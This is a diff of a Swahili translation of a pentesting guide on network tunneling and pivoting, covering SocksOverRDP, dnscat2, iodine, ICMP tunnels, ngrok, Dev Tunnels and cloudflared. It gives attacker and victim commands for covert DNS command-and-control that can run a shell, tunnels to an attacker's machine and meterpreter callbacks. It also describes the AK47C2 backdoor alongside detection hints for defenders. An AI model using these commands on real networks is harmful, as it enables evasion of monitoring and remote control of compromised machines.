+1. [Faili za jozi za SocksOverRDP za x64](https://github.com/nccgroup/SocksOverRDP/releases) - Zana hii hutumia `Dynamic Virtual Channels` (`DVC`) kutoka kwenye kipengele cha Huduma ya Eneo-kazi la Mbali cha Windows. DVC inahusika na **kupitisha paketi kupitia muunganisho wa RDP**.
+2. [Faili ya jozi inayobebeka ya Proxifier](https://www.proxifier.com/download/#win-tab)
 
-Kwenye kompyuta yako ya client, pakia **`SocksOverRDP-Plugin.dll`** kama ifuatavyo:
+Kwenye kompyuta yako ya mteja, pakia **`SocksOverRDP-Plugin.dll`** kama ifuatavyo:
 
 ```bash
 # Load SocksOverRDP.dll using regsvr32.exe
 C:\SocksOverRDP-x64> regsvr32.exe SocksOverRDP-Plugin.dll
 ```
 
-Sasa tunaweza **kuunganisha** kwenye **mwathiriwa** kupitia **RDP** kwa kutumia **`mstsc.exe`**, na tunapaswa kupokea **prompt** inayosema kuwa **SocksOverRDP plugin** imewezeshwa, na itasikiliza kwenye **127.0.0.1:1080**.
+Sasa tunaweza **kuunganisha** kwenye **mashine ya mwathiriwa** kupitia **RDP** kwa kutumia **`mstsc.exe`**, na tunapaswa kupokea **ujumbe** unaosema kuwa **programu-jalizi ya SocksOverRDP imewashwa**, nayo **itasikiliza** kwenye **127.0.0.1:1080**.
 
-**Unganisha** kupitia **RDP**, kisha pakia na utekeleze binary ya `SocksOverRDP-Server.exe` kwenye mashine ya mwathiriwa:
+**Unganisha** kupitia **RDP** na upakie kisha utekeleze faili la programu ya `SocksOverRDP-Server.exe` kwenye mashine ya mwathiriwa:
 
 ```
 C:\SocksOverRDP-x64> SocksOverRDP-Server.exe
 ```
 
-Sasa, thibitisha kwenye mashine yako (attacker) kwamba port 1080 inasikiliza:
+Sasa, thibitisha kwenye mashine yako (ya mshambuliaji) kwamba mlango wa 1080 unasikiliza:
 
 ```
 netstat -antb | findstr 1080
 ```
 
-Sasa unaweza kutumia [**Proxifier**](https://www.proxifier.com/) kuelekeza trafiki kupitia port hiyo.<sup>[[26]](#references)</sup>
+Sasa unaweza kutumia [**Proxifier**](https://www.proxifier.com/) kuelekeza trafiki kupitia mlango huo.<sup>[[26]](#references)</sup>
 
-### Uwindaji wa RDP virtual-channel
+### <span class="translation-source-anchor" id="rdp-virtual-channel-hunting"></span>Uwindaji wa chaneli pepe za RDP
 
-[`rdp2tcp`](../network-services-pentesting/pentesting-rdp.md#rdp-virtual-channel-tunneling) ni tunnel nyingine ya RDP virtual-channel; jina lake la channel chaguomsingi ni `rdp2tcp`, ingawa operator anaweza kuchagua jina tofauti.<sup>[[56]](#references)</sup> Uundaji na kufungwa kwa channel hurekodiwa katika `Microsoft-Windows-RemoteDesktopServices-RdpCoreTS/Operational` kama event ID **132** na **148**. Tafuta `rdp2tcp` na majina ya channel yasiyo ya kawaida/ya nasibu, kisha yalinganishe na channel zinazotarajiwa kama vile `XPSRD`, `cliprdr`, na `Microsoft::Windows::RDS::DisplayControl`.<sup>[[58]](#references)</sup>
+[`rdp2tcp`](../network-services-pentesting/pentesting-rdp.md#rdp-virtual-channel-tunneling) ni handaki lingine la chaneli pepe ya RDP; jina lake chaguomsingi la chaneli ni `rdp2tcp`, ingawa mwendeshaji anaweza kuchagua jina tofauti.<sup>[[56]](#references)</sup> Uundaji na ufungaji wa chaneli hurekodiwa katika `Microsoft-Windows-RemoteDesktopServices-RdpCoreTS/Operational` kama vitambulisho vya matukio **132** na **148**. Tafuta `rdp2tcp` na majina ya chaneli yasiyo ya kawaida/ya nasibu, kisha yalinganishe na chaneli zinazotarajiwa kama vile `XPSRD`, `cliprdr`, na `Microsoft::Windows::RDS::DisplayControl`.<sup>[[58]](#references)</sup>
 
-## Kuelekeza Windows GUI Apps kupitia Proxy
+## <span class="translation-source-anchor" id="proxify-windows-gui-apps"></span>Kuelekeza programu za GUI za Windows kupitia proksi
 
-Unaweza kufanya Windows GUI apps zipitie proxy kwa kutumia [**Proxifier**](https://www.proxifier.com/).<sup>[[26]](#references)</sup>\
-Katika **Profile -> Proxy Servers**, ongeza IP na port ya SOCKS server.\
-Katika **Profile -> Proxification Rules**, ongeza jina la programu ya kuelekeza kupitia proxy pamoja na miunganisho kwenye IP unazotaka kuelekeza kupitia proxy; sheria za Proxifier zinaweza kulinganisha programu, host lengwa na port.<sup>[[27]](#references)</sup>
+Unaweza kufanya programu za GUI za Windows zitembelee tovuti kupitia proksi kwa kutumia [**Proxifier**](https://www.proxifier.com/).<sup>[[26]](#references)</sup>\
+Katika **Profile -> Proxy Servers** , ongeza IP na mlango wa seva ya SOCKS.\
+Katika **Profile -> Proxification Rules** , ongeza jina la programu ya kuelekeza kupitia proksi na miunganisho ya IP unazotaka kuelekeza kupitia proksi; kanuni za Proxifier zinaweza kulinganisha programu, seva pangishi lengwa na milango.<sup>[[27]](#references)</sup>
 
-## Kupitisha Tunnel kupitia NTLM proxy
+## <span class="translation-source-anchor" id="tunnel-through-an-ntlm-proxy"></span>Kupitisha handaki kupitia proksi ya NTLM
 
-Zana iliyotajwa awali, **Rpivot**, inaweza kuelekeza trafiki kupitia proxy inayothibitisha kwa NTLM. **OpenVPN** pia inaweza kuelekeza trafiki kupitia proxy hiyo ikisanidiwa kwa kutumia auth file na mbinu ya NTLMv2; huku ni kupita kwenye proxy, si kukwepa uthibitishaji wa proxy.<sup>[[20]](#references)[[28]](#references)</sup>
+Zana iliyotajwa awali, **Rpivot**, inaweza kupitisha trafiki kupitia proksi inayothibitisha kwa NTLM. **OpenVPN** pia inaweza kuelekeza trafiki kupitia proksi kama hiyo ikiwa imesanidiwa kwa faili ya uthibitishaji na mbinu ya NTLMv2; huku ni kupita kupitia proksi, si kukwepa uthibitishaji wa proksi.<sup>[[20]](#references)[[28]](#references)</sup>
 
 ```bash
 http-proxy <proxy_ip> 8080 <file_with_creds> ntlm2
@@ -632,8 +632,8 @@ http-proxy <proxy_ip> 8080 <file_with_creds> ntlm2
 
 [http://cntlm.sourceforge.net/](http://cntlm.sourceforge.net/)
 
-Cntlm hujithibitisha kwa proxies za NTLM za upstream, hufungua listeners za ndani, na inaweza kuelekeza port ya tunnel ya ndani kwenye huduma lengwa; kisha clients wanaweza kutumia port hiyo ya ndani.<sup>[[29]](#references)</sup>\
-Kwa mfano, kusambaza port 443.
+Cntlm huthibitisha utambulisho kwenye proksi za NTLM za juu ya mkondo, hufungua milango ya kusikilizia ya ndani, na inaweza kuunganisha mlango wa handaki ya ndani na huduma lengwa; kisha wateja wanaweza kutumia mlango huo wa ndani.<sup>[[29]](#references)</sup>\
+Kwa mfano, mlango huo wa kuelekeza ni 443
 
 ```
 Username Alice
@@ -643,20 +643,20 @@ Proxy 10.0.0.10:8080
 Tunnel 2222:<attackers_machine>:443
 ```
 
-Sasa, ukiweka kwa mfano huduma ya **SSH** kwenye victim isikilize kwenye port 443, unaweza kuiunganisha kupitia port 2222 ya attacker.<sup>[[29]](#references)</sup>\
-Unaweza pia kutumia **meterpreter** inayounganisha kwenye localhost:443 huku attacker akisikiliza kwenye port 2222.<sup>[[29]](#references)</sup>
+Sasa, ukiisanidi kwa mfano huduma ya **SSH** kwenye mashine ya mwathiriwa isikilize kwenye mlango wa 443, unaweza kuiunganisha kupitia mlango wa 2222 wa mshambuliaji.<sup>[[29]](#references)</sup>\
+Unaweza pia kutumia **meterpreter** inayounganisha kwenye localhost:443 huku mshambuliaji akisikiliza kwenye mlango wa 2222.<sup>[[29]](#references)</sup>
 
 ## YARP
 
-YARP (Yet Another Reverse Proxy) ni toolkit ya Microsoft ya reverse proxy ya .NET. Unaweza kuipata hapa: [https://github.com/microsoft/reverse-proxy](https://github.com/microsoft/reverse-proxy).<sup>[[30]](#references)</sup>
+YARP (Yet Another Reverse Proxy) ni zana ya Microsoft ya .NET ya kutengeneza proksi ya kurudi nyuma. Unaweza kuipata hapa: [https://github.com/microsoft/reverse-proxy](https://github.com/microsoft/reverse-proxy).<sup>[[30]](#references)</sup>
 
-## DNS Tunneling
+## <span class="translation-source-anchor" id="dns-tunneling"></span>Uwekaji handaki wa DNS
 
 ### Iodine
 
 [https://code.kryo.se/iodine/](https://code.kryo.se/iodine/)
 
-Iodine huunda tunnel ya IPv4 kupitia DNS queries na hutumia interfaces za TUN; usanidi ulioandikwa unahitaji ruhusa zinazohitajika ili kuunda interfaces hizo kwenye ncha zote mbili.<sup>[[31]](#references)</sup>
+Iodine huunda handaki la IPv4 kupitia maswali ya DNS na hutumia violesura vya TUN; usanidi ulioandikwa unahitaji ruhusa zinazohitajika ili kuunda violesura hivyo kwenye ncha zote mbili.<sup>[[31]](#references)</sup>
 
 ```
 attacker> iodined -f -c -P P@ssw0rd 1.1.1.1 tunneldomain.com
@@ -664,7 +664,7 @@ victim> iodine -f -P P@ssw0rd tunneldomain.com -r
 #You can see the victim at 1.1.1.2
 ```
 
-Usafirishaji wa DNS una gharama ya ziada kubwa kuliko TCP ya moja kwa moja na kwa kawaida huwa polepole; unaweza kuunda muunganisho wa SSH uliobanwa kupitia handaki hili kwa kutumia:<sup>[[31]](#references)</sup>
+Usafirishaji wa DNS una gharama ya ziada kubwa kuliko TCP ya moja kwa moja na kwa kawaida huwa wa polepole; unaweza kuunda muunganisho wa SSH uliobanwa kupitia handaki hili kwa kutumia:<sup>[[31]](#references)</sup>
 
 ```
 ssh <user>@1.1.1.2 -C -c blowfish-cbc,arcfour -o CompressionLevel=9 -D 1080
@@ -672,9 +672,9 @@ ssh <user>@1.1.1.2 -C -c blowfish-cbc,arcfour -o CompressionLevel=9 -D 1080
 
 ### DNSCat2
 
-[**Pakua hapa**](https://github.com/iagox86/dnscat2)**.**
+[**Pakua hapa**](https://github.com/iagox86/dnscat2).
 
-Dnscat2 huanzisha channel iliyosimbwa kwa njia fiche ya command-and-control kupitia DNS; amri za server na client zilizo hapa chini zinafuata matumizi yaliyoandikwa kwenye nyaraka zake.<sup>[[32]](#references)</sup>
+Dnscat2 huanzisha njia ya mawasiliano ya amri na udhibiti iliyosimbwa kwa njia fiche kupitia DNS; amri za seva na mteja hapa chini zinafuata matumizi yaliyorekodiwa.<sup>[[32]](#references)</sup>
 
 ```bash
 attacker> ruby ./dnscat2.rb tunneldomain.com
@@ -685,74 +685,74 @@ attacker> ruby dnscat2.rb --dns host=10.10.10.10,port=53,domain=mydomain.local -
 victim> ./dnscat2 --dns host=10.10.10.10,port=5353
 ```
 
-#### **Katika PowerShell**
+#### <span class="translation-source-anchor" id="in-powershell"></span>**Katika PowerShell**
 
-Unaweza kutumia [**dnscat2-powershell**](https://github.com/lukebaggett/dnscat2-powershell) kuendesha client ya dnscat2 katika PowerShell; README yake inaeleza vigezo vya `Start-Dnscat2` vilivyoonyeshwa hapa chini.<sup>[[33]](#references)</sup>
+Unaweza kutumia [**dnscat2-powershell**](https://github.com/lukebaggett/dnscat2-powershell) kuendesha mteja wa dnscat2 katika PowerShell; faili yake ya README inaeleza vigezo vya `Start-Dnscat2` vilivyoonyeshwa hapa chini.<sup>[[33]](#references)</sup>
 
 ```
 Import-Module .\dnscat2.ps1
 Start-Dnscat2 -DNSserver 10.10.10.10 -Domain mydomain.local -PreSharedSecret somesecret -Exec cmd
 ```
 
-#### **Port forwarding kwa dnscat**
+#### <span class="translation-source-anchor" id="port-forwarding-with-dnscat"></span>**Kuelekeza upya bandari kwa dnscat**
 
-Amri ya `listen` ya mwingiliano ya Dnscat2 huelekeza msikilizaji wa ndani kwenye hosti na port ya mbali.<sup>[[32]](#references)</sup>
+Amri ya mwingiliano ya dnscat2 ya `listen` huunganisha kisikilizaji cha ndani na seva pangishi na bandari ya mbali.<sup>[[32]](#references)</sup>
 
 ```bash
 session -i <sessions_id>
 listen [lhost:]lport rhost:rport #Ex: listen 127.0.0.1:8080 10.0.0.20:80, this bind 8080port in attacker host
 ```
 
-#### Badilisha DNS ya proxychains
+#### <span class="translation-source-anchor" id="change-proxychains-dns"></span>Badilisha DNS ya proxychains
 
-Proxychains-ng huunganisha hooks kwenye miunganisho ya TCP iliyounganishwa kwa nguvu na haiwezi kusafirisha UDP au ICMP; uelekezaji wa DNS kupitia proxy unaweza kusanidiwa, kwa hivyo kagua `proxychains.conf` iliyosakinishwa na helper ya resolver badala ya kudhani kuwa kuna resolver ya umma isiyobadilika. Skripti za zamani za `proxyresolv` hufichua `PROXY_DNS_SERVER` kwa ajili ya kuchagua resolver; tumia resolver inayoweza kufikiwa kutoka kwenye pivot inapohitajika majina ya ndani.<sup>[[34]](#references)[[35]](#references)</sup>
+Proxychains-ng huingilia miunganisho ya TCP iliyounganishwa kwa nguvu na haiwezi kusafirisha UDP au ICMP; uelekezaji wa DNS kupitia proksi unaweza kusanidiwa, kwa hiyo kagua `proxychains.conf` iliyosakinishwa na zana saidizi ya utatuzi wa majina badala ya kudhani kuwa kuna seva ya umma isiyobadilika. Hati za zamani za `proxyresolv` hufichua `PROXY_DNS_SERVER` kwa ajili ya kuchagua seva ya utatuzi wa majina; tumia seva inayoweza kufikiwa kutoka kwenye sehemu ya kuingilia ikiwa majina ya ndani yanahitajika.<sup>[[34]](#references)[[35]](#references)</sup>
 
-## Tunnels katika Go
+## <span class="translation-source-anchor" id="tunnels-in-go"></span>Vichuguu katika Go
 
 [https://github.com/hotnops/gtunnel](https://github.com/hotnops/gtunnel)
 
-### C2 Maalum ya DNS TXT / HTTP JSON (AK47C2)
+### <span class="translation-source-anchor" id="custom-dns-txt--http-json-c2-ak47c2"></span>C2 maalum ya DNS TXT / HTTP JSON (AK47C2)
 
-Mhusika Storm-2603 aliunda **C2 ya njia mbili ("AK47C2")** inayotumia vibaya trafiki ya **DNS** inayotoka na ya **HTTP POST** isiyosimbwa kwa njia fiche pekee — itifaki mbili ambazo hazizuiwi mara chache kwenye mitandao ya kampuni.<sup>[[2]](#references)</sup>
+Mhusika Storm-2603 aliunda **C2 ya njia mbili ("AK47C2")** inayotumia vibaya *trafiki ya kutoka tu* ya **DNS** na **HTTP POST ya kawaida** – itifaki mbili ambazo mara chache huzuiwa kwenye mitandao ya kampuni.<sup>[[2]](#references)</sup>
 
 1. **Hali ya DNS (AK47DNS)**
-   • Huzalisha SessionID ya herufi 5 bila mpangilio (kwa mfano, `H4T14`).  
-   • Huongeza `1` mwanzoni kwa *maombi ya kazi* au `2` kwa *matokeo*, kisha huunganisha sehemu tofauti (flags, SessionID, jina la kompyuta).  
-   • Kila sehemu **husimbwa kwa XOR kwa kutumia ufunguo wa ASCII `VHBD@H`**, hubadilishwa kuwa hex, na kuunganishwa kwa nukta — kisha huishia kwa domain inayodhibitiwa na mshambuliaji:
+   • Hutengeneza SessionID ya nasibu yenye herufi 5 (k.m. `H4T14`).  
+   • Huongeza `1` mwanzoni kwa ajili ya *maombi ya kazi* au `2` kwa ajili ya *matokeo* , kisha huunganisha sehemu tofauti (bendera, SessionID, jina la kompyuta).  
+   • Kila sehemu **husimbwa kwa XOR kwa kutumia ufunguo wa ASCII `VHBD@H`**, hubadilishwa kuwa mfumo wa heksadesimali na kuunganishwa kwa nukta – kisha mwisho huongezwa kikoa kinachodhibitiwa na mshambuliaji:
 
    ```text
    <1|2><SessionID>.a<SessionID>.<Computer>.update.updatemicfosoft.com
    ```
 
-   • Maombi hutumia `DnsQuery()` kwa rekodi za **TXT** (na **MG** kama njia mbadala).  
-   • Jibu linapozidi biti 0xFF, backdoor hugawanya data katika vipande vya baiti 63 na kuingiza alama:
-     `s<SessionID>t<TOTAL>p<POS>` ili seva ya C2 iweze kuvipanga upya.
+   • Maombi hutumia `DnsQuery()` kwa rekodi za **TXT** (na **MG** kama mbadala).  
+   • Jibu linapozidi baiti 0xFF, mlango wa nyuma **hugawa vipande** data katika sehemu za baiti 63 na kuingiza alama:
+     `s<SessionID>t<TOTAL>p<POS>` ili seva ya C2 iweze kuzipanga upya.
 
-2. **HTTP mode (AK47HTTP)**
+2. **Hali ya HTTP (AK47HTTP)**
    • Huunda bahasha ya JSON:
    ```json
    {"cmd":"","cmd_id":"","fqdn":"<host>","result":"","type":"task"}
    ```
-   • Blobu nzima huwekwa XOR kwa `VHBD@H` → hex → hutumwa kama mwili wa **`POST /`** wenye kichwa `Content-Type: text/plain`.
-   • Jibu hutumia usimbaji huohuo, na sehemu ya `cmd` hutekelezwa kwa `cmd.exe /c <command> 2>&1`.
+   • Kifurushi kizima husimbwa kwa XOR kwa kutumia `VHBD@H` → hubadilishwa kuwa heksadesimali → hutumwa kama kiini cha **`POST /`** chenye kichwa `Content-Type: text/plain`.
+   • Jibu hufuata usimbaji huohuo na sehemu ya `cmd` hutekelezwa kwa `cmd.exe /c <command> 2>&1`.
 
-Maelezo ya Blue Team
-• Tafuta **TXT queries** zisizo za kawaida ambazo lebo yake ya kwanza ni nambari ndefu za hexadecimal na huishia kila mara kwenye domain moja isiyo ya kawaida.  
-• Ufunguo wa XOR usiobadilika unaofuatwa na ASCII-hex ni rahisi kugundua kwa YARA: `6?56484244?484` (`VHBD@H` katika hex).  
-• Kwa HTTP, weka alama kwenye miili ya POST ya text/plain ambayo ina hex pekee na urefu wake ni kizidisho cha baiti mbili.
+Vidokezo kwa timu ya ulinzi
+• Tafuta **maswali yasiyo ya kawaida ya TXT** ambayo lebo yake ya kwanza ina mfuatano mrefu wa heksadesimali na huishia kila mara kwenye kikoa kimoja adimu.  
+• Ufunguo wa XOR usiobadilika unaofuatwa na heksadesimali ya ASCII ni rahisi kugundua kwa YARA: `6?56484244?484` (`VHBD@H` katika heksadesimali).  
+• Kwa HTTP, weka alama kwa viini vya POST vya text/plain ambavyo vina heksadesimali pekee na idadi ya baiti inayogawanyika kwa mbili.
 
 {{#note}}
-Channel hii huweka kila lebo ya sub-domain ndani ya kikomo cha DNS cha okteti 63, lakini kufuata tu masharti ya protocol hakufanyi iwe fiche; domain zisizo za kawaida, lebo ndefu za hexadecimal, na idadi ya queries bado ni viashiria vya kugunduliwa.<sup>[[2]](#references)[[36]](#references)</sup>
+Kila lebo ya kikoa kidogo kwenye njia hii hubaki ndani ya kikomo cha DNS cha okteti 63, lakini kufuata itifaki pekee hakuifanyi isionekane; vikoa adimu, lebo ndefu za heksadesimali na wingi wa maswali bado ni viashiria vya ugunduzi.<sup>[[2]](#references)[[36]](#references)</sup>
 {{#endnote}}
 
-## ICMP Tunneling
+## <span class="translation-source-anchor" id="icmp-tunneling"></span>Uchimbaji wa handaki la ICMP
 
-### Hans
+### <span class="translation-source-anchor" id="hans"></span>Yake
 
 [https://github.com/friedrich/hans](https://github.com/friedrich/hans)\
 [https://github.com/albertzak/hanstunnel](https://github.com/albertzak/hanstunnel)
 
-Hans inaeleza tunnel ya IPv4-over-ICMP inayotumia kifaa cha TUN na ICMP echo requests; usanidi wake unahitaji ruhusa za kutosha kuunda interface.<sup>[[37]](#references)</sup>
+Hans inaeleza handaki la IPv4 kupitia ICMP kwa kutumia kifaa cha TUN na maombi ya mwangwi ya ICMP; usanidi huo unahitaji ruhusa za kutosha kuunda kiolesura.<sup>[[37]](#references)</sup>
 
 ```bash
 ./hans -v -f -s 1.1.1.1 -p P@ssw0rd #Start listening (1.1.1.1 is IP of the new vpn connection)
@@ -764,7 +764,7 @@ ping 1.1.1.100 #After a successful connection, the victim will be in the 1.1.1.1
 
 [**Pakua hapa**](https://github.com/utoni/ptunnel-ng.git).
 
-ptunnel-ng husafirisha miunganisho ya TCP kupitia ICMP na hutumia chaguo za `-p`, `-l`, `-r`, na `-R` zilizoonyeshwa hapa chini kwa proxy, msikilizaji wa ndani, host lengwa, na port lengwa.<sup>[[38]](#references)</sup>
+ptunnel-ng husafirisha miunganisho ya TCP kupitia ICMP na hutumia chaguo za `-p`, `-l`, `-r`, na `-R` zilizoonyeshwa hapa chini kwa proksi, kisikilizaji cha ndani, seva pangishi lengwa na mlango lengwa.<sup>[[38]](#references)</sup>
 
 ```bash
 # Generate it
@@ -782,12 +782,12 @@ ssh -D 9050 -p 2222 -l user 127.0.0.1
 
 ## ngrok
 
-[**ngrok**](https://ngrok.com/) ni agent ya kuweka huduma za mtandao wa ndani mtandaoni kupitia handaki salama; CLI yake inaeleza endpoints za HTTP, TCP na URL za faili, na hostname ya endpoint inayoonyeshwa inaweza kutofautiana kulingana na endpoint na akaunti.<sup>[[39]](#references)</sup>
+[**ngrok**](https://ngrok.com/) ni wakala wa kuweka huduma za mtandao za ndani mtandaoni kupitia handaki salama; CLI yake inaandika kuhusu vituo vya URL vya HTTP, TCP na faili, na jina la seva pangishi la kituo lililochapishwa linaweza kutofautiana kulingana na kituo na akaunti.<sup>[[39]](#references)</sup>
 
-### Usakinishaji
+### <span class="translation-source-anchor" id="installation"></span>Usakinishaji
 
 - Fungua akaunti: https://ngrok.com/signup
-- Upakuaji wa client:
+- Pakua mteja:
 
 ```bash
 tar xvzf ~/Downloads/ngrok-v3-stable-linux-amd64.tgz -C /usr/local/bin
@@ -796,13 +796,13 @@ chmod a+x ./ngrok
 ./ngrok config edit
 ```
 
-### Matumizi ya msingi
+### <span class="translation-source-anchor" id="basic-usages"></span>Matumizi ya msingi
 
 **Nyaraka:** [https://ngrok.com/docs/getting-started/](https://ngrok.com/docs/getting-started/).
 
-_Agent pia inasaidia chaguo za uthibitishaji na TLS inapohitajika.<sup>[[39]](#references)</sup>_
+_Wakala pia hutumia chaguo za uthibitishaji na TLS inapohitajika.<sup>[[39]](#references)</sup>_
 
-#### Tunneling TCP
+#### <span class="translation-source-anchor" id="tunneling-tcp"></span>Kuweka handaki la TCP
 
 ```bash
 # Pointing to 0.0.0.0:4444
@@ -812,21 +812,21 @@ _Agent pia inasaidia chaguo za uthibitishaji na TLS inapohitajika.<sup>[[39]](#r
 # Remote connect (example): nc $(dig +short 0.tcp.ngrok.io) 12345
 ```
 
-#### Kuweka faili wazi kupitia HTTP
+#### <span class="translation-source-anchor" id="exposing-files-with-http"></span>Kufichua faili kwa kutumia HTTP
 
 ```bash
 ./ngrok http file:///tmp/httpbin/
 # Example of resulting link: https://abcd-1-2-3-4.ngrok.io/
 ```
 
-#### Sniffing maombi ya HTTP
+#### <span class="translation-source-anchor" id="sniffing-http-calls"></span>Kukagua miito ya HTTP
 
-_Useful for XSS,SSRF,SSTI ..._\
-Wakala wa kujitegemea huweka kiolesura chake cha ukaguzi wa HTTP kwenye `http://127.0.0.1:4040` kwa chaguomsingi; kiolesura hiki ni cha trafiki ya HTTP.<sup>[[40]](#references)</sup>
+_Inafaa kwa XSS, SSRF, SSTI ..._\
+Wakala wa kujitegemea hufichua kiolesura chake cha ukaguzi wa HTTP kwenye `http://127.0.0.1:4040` kwa chaguomsingi; kiolesura hiki ni cha trafiki ya HTTP.<sup>[[40]](#references)</sup>
 
-#### Tunneling huduma ya ndani ya HTTP
+#### <span class="translation-source-anchor" id="tunneling-internal-http-service"></span>Kuweka handaki la huduma ya ndani ya HTTP
 
-Chaguo la `--host-header=rewrite` hubadilisha kichwa cha `Host` cha HTTP cha upstream ili kilingane na huduma ya ndani.<sup>[[41]](#references)</sup>
+Chaguo la `--host-header=rewrite` huandika upya kichwa cha HTTP cha `Host` kinachoelekezwa kwenye seva ya juu ili kilingane na huduma ya ndani.<sup>[[41]](#references)</sup>
 
 ```bash
 ./ngrok http localhost:8080 --host-header=rewrite
@@ -835,12 +835,12 @@ Chaguo la `--host-header=rewrite` hubadilisha kichwa cha `Host` cha HTTP cha ups
 ./ngrok http localhost:8080 --host-header=rewrite --auth="myuser:mysuperpassword"
 ```
 
-#### Mfano rahisi wa usanidi wa ngrok.yaml
+#### <span class="translation-source-anchor" id="ngrokyaml-simple-configuration-example"></span>Mfano rahisi wa usanidi wa ngrok.yaml
 
-Hii hutumia ngrok Agent Config v2; tunnels zilizopewa majina hutumia `proto` na `addr`, na huanzishwa kwa `ngrok start`.<sup>[[42]](#references)</sup> Hufungua tunnels 3:
+Hii hutumia Ngrok Agent Config v2; handaki zenye majina hutumia `proto` na `addr` na huanzishwa kwa `ngrok start`.<sup>[[42]](#references)</sup> Hufungua handaki 3:
 
-- 2 TCP
-- 1 HTTP yenye uwasilishaji wa faili tuli kutoka /tmp/httpbin/
+- 2 za TCP
+- 1 ya HTTP yenye uwasilishaji wa faili tuli kutoka /tmp/httpbin/
 
 ```yaml
 version: 2
@@ -856,9 +856,9 @@ tunnels:
     addr: file:///tmp/httpbin/
 ```
 
-## Microsoft Dev Tunnels
+## <span class="translation-source-anchor" id="microsoft-dev-tunnels"></span>Vichuguu vya Wasanidi vya Microsoft
 
-Microsoft Dev Tunnels zinaweza kuchapisha huduma ya ndani inayotumia TCP kupitia miundombinu ya relay ya Microsoft. CLI ya host huunda tunnel inayotoka, huku `devtunnel connect` ikiunda upya port iliyohostiwa kwenye client; kwa chaguomsingi, tunnels zinahitaji uthibitishaji isipokuwa vidhibiti vya ufikiaji vilainishwe kimakusudi.<sup>[[55]](#references)[[58]](#references)</sup>
+Microsoft Dev Tunnels inaweza kuchapisha huduma ya ndani inayotegemea TCP kupitia miundombinu ya relay ya Microsoft. CLI ya seva pangishi huunda handaki la kutoka, huku `devtunnel connect` ikiunda upya mlango uliopangishwa kwenye mteja; handaki huhitaji uthibitishaji kwa chaguomsingi isipokuwa vidhibiti vya ufikiaji vililegezewe kimakusudi.<sup>[[55]](#references)[[58]](#references)</sup>
 
 ```bash
 # Compromised/pivot host: publish its local RDP service
@@ -871,15 +871,15 @@ devtunnel connect <TUNNEL_ID>
 xfreerdp /u:<USER> /v:127.0.0.1:3389
 ```
 
-Hii inaweza kufichua RDP kupitia `*.devtunnels.ms` bila kufungua listener mpya ya inbound kwenye perimeter. Inaweza pia kuunganishwa na RDP virtual-channel tunnel kama `rdp2tcp`, na kugeuza kipindi cha RDP kuwa pivot ya hatua ya pili kwa traffic yoyote ya TCP.<sup>[[58]](#references)</sup>
+Hii inaweza kufichua RDP kupitia `*.devtunnels.ms` bila kufungua msikilizaji mpya wa miunganisho inayoingia kwenye mpaka wa mtandao. Inaweza pia kuunganishwa na handaki la chaneli pepe la RDP kama vile `rdp2tcp`, na kugeuza kipindi cha RDP kuwa njia ya hatua ya pili ya kupitisha trafiki holela ya TCP.<sup>[[58]](#references)</sup>
 
-Kwa uchunguzi, linganisha utekelezaji wa Dev Tunnels CLI na traffic ya DNS/TLS kwenda `*.devtunnels.ms` pamoja na matukio yasiyotarajiwa ya RDP virtual-channel. Tunnel iliyothibitishwa si salama kwa sababu tu inatumia relay inayomilikiwa na Microsoft.<sup>[[58]](#references)</sup>
+Kwa ufuatiliaji wa vitisho, linganisha utekelezaji wa CLI ya Dev Tunnels na trafiki ya DNS/TLS kwenda `*.devtunnels.ms` pamoja na matukio yasiyotarajiwa ya chaneli pepe za RDP. Handaki lililoidhinishwa si salama kwa sababu tu linatumia relay inayomilikiwa na Microsoft.<sup>[[58]](#references)</sup>
 
-## Cloudflared (Cloudflare Tunnel)
+## <span class="translation-source-anchor" id="cloudflared-cloudflare-tunnel"></span>Cloudflared (Handaki ya Cloudflare)
 
-Kiunganishi cha Cloudflare Tunnel, `cloudflared`, huanzisha miunganisho ya outbound; programu zilizochapishwa zinaweza kuelekeza HTTP, HTTPS, TCP, SSH na RDP, ilhali quick tunnels zimekusudiwa kwa uendelezaji wa HTTP.<sup>[[43]](#references)[[45]](#references)</sup>
+Kiunganishi cha Cloudflare Tunnel, `cloudflared`, huanzisha miunganisho ya kutoka nje; programu zilizochapishwa zinaweza kuelekeza HTTP, HTTPS, TCP, SSH na RDP, ilhali handaki za haraka zimekusudiwa kwa uundaji wa HTTP.<sup>[[43]](#references)[[45]](#references)</sup>
 
-### Quick tunnel one-liner
+### <span class="translation-source-anchor" id="quick-tunnel-one-liner"></span>Amri fupi ya kuanzisha handaki la haraka
 
 ```bash
 # Expose a local web service listening on 8080
@@ -887,18 +887,18 @@ cloudflared tunnel --url http://localhost:8080
 # => Generates https://<random>.trycloudflare.com that forwards to 127.0.0.1:8080
 ```
 
-### Asili ya SOCKS5 (hali ya zamani)
+### <span class="translation-source-anchor" id="socks5-origin-legacy-mode"></span>Chanzo cha SOCKS5 (hali ya zamani)
 
-Alama ya zamani `--socks5` huiambia `cloudflared` kwamba origin ya ndani inatumia SOCKS5; haiundi kisikilizaji cha ndani cha SOCKS5. Kwa tunnel inayodhibitiwa, `originRequest.proxyType: socks` husanidi ushughulikiaji wa origin ya SOCKS5.<sup>[[44]](#references)</sup>
+Bendera ya zamani ya `--socks5` huiambia `cloudflared` kwamba chanzo cha ndani kinatumia SOCKS5; haifungui kisikilizaji cha ndani cha SOCKS5. Kwa handaki linalosimamiwa, `originRequest.proxyType: socks` husanidi ushughulikiaji wa chanzo cha SOCKS5.<sup>[[44]](#references)</sup>
 
 ```bash
 # Expose a local SOCKS5-speaking origin (legacy syntax)
 cloudflared tunnel --url socks5://localhost:1080 --socks5
 ```
 
-### Handaki endelevu kwa kutumia DNS
+### <span class="translation-source-anchor" id="persistent-tunnels-with-dns"></span>Handaki zinazoendelea zenye DNS
 
-Usanidi wa tunnel unaodhibitiwa ndani ya mfumo hutumia funguo za herufi ndogo `tunnel`, `credentials-file`, na `url` kama inavyoonyeshwa hapa chini.<sup>[[46]](#references)</sup>
+Usanidi wa handaki inayosimamiwa ndani hutumia vitufe vya herufi ndogo `tunnel`, `credentials-file` na `url` kama inavyoonyeshwa hapa chini.<sup>[[46]](#references)</sup>
 
 ```bash
 cloudflared tunnel create mytunnel
@@ -915,13 +915,13 @@ Anzisha kiunganishi:
 cloudflared tunnel run mytunnel
 ```
 
-Kiunganishi huanzisha miunganisho ya nje na, kwa chaguomsingi, hujadiliana kutumia QUIC na kurudi kwenye HTTP/2 ikishindikana; usidhani kuwa kila usanidi unatumia TCP/443. Kiendeshe kwa ruhusa zinazohitajika tu na usanidi wako.<sup>[[43]](#references)[[47]](#references)</sup>
